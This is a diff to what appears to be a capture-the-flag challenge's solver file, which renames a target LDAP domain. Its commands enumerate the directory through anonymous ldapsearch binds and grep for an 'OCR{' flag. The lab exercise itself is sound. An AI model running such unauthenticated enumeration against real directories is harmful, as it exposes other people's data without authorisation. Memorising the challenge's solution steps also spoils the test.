@@ -17,9 +17,9 @@ solver:
     expect: open
   - name: Enumerate Base DN via Root DSE
     command: ldapsearch -x -H ldap://{target.target} -b '' -s base namingContexts 2>&1 | grep namingContexts
-    expect: dc=financecorp,dc=local
+    expect: dc=trailline,dc=local
   - name: LDAP search for flag
-    command: ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{')
+    command: ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{')
     expect: OCR{
 expected_flag_count: 1
 expected_flag: '{flag}'
